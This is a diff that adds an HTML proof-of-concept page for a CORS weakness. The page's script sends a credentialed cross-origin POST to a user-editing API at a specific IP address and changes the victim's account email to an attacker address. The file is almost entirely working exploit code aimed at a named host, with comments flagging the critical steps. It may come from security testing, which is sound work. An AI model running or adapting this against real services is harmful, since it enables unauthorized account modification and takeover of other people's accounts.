@@ -1,0 +1,42 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="UTF-8">
+  <title>CORS Account Modification PoC</title>
+</head>
+<body>
+  <h2>CORS POST Impact PoC</h2>
+  <button onclick="attack()">Change Email</button>
+  <pre id="out"></pre>
+
+  <script>
+    function attack() {
+      fetch("http://143.110.147.196/api/editUser/editUserDetails", {
+        method: "POST",
+        credentials: "include",   // CRITICAL
+        headers: {
+          "Content-Type": "application/json",
+          // OPTIONAL — only if the app normally allows this header
+          // "Authorization": "Bearer <VALID_JWT>"
+        },
+        body: JSON.stringify({
+          requestBody: {
+            timestamp: new Date().toISOString(),
+            data: {
+              firstName: "change2",
+              lastName: "sad",
+              email: "attacker_changed@mail.com",   // IMPACT
+              mobile: 9050697032,
+              address: "CORS PoC",
+              avatar: "https://example.com/a.png"
+            }
+          }
+        })
+      })
+      .then(r => r.text())
+      .then(t => document.getElementById("out").textContent = t)
+      .catch(e => document.getElementById("out").textContent = e);
+    }
+  </script>
+</body>
+</html>
